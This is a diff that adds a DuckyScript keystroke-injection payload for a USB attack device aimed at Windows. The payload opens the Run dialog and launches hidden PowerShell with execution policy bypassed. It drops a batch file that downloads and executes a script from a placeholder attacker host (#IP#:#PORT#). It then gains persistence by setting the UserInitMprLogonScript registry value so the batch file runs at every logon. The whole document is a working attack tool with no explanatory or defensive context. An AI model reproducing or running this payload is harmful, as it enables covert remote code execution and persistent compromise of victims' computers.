@@ -1,0 +1,12 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "New-Item -Path "$env:USERPROFILE\docs" -ItemType
+STRING  Directory -Force|Out-Null;Set-Content "$env:USERPROFILE\docs\l.bat" 'powershell -w hidden -nop
+STRING  -ep bypass -c IEX((New-Object
+STRING  Net.WebClient).DownloadString(''http://#IP#:#PORT#/s.ps1''))';reg add 'HKCU\Environment' /v
+STRING  UserInitMprLogonScript /t REG_SZ /d "%USERPROFILE%\docs\l.bat" /f"
+ENTER
+DELAY 2500
+ALT y
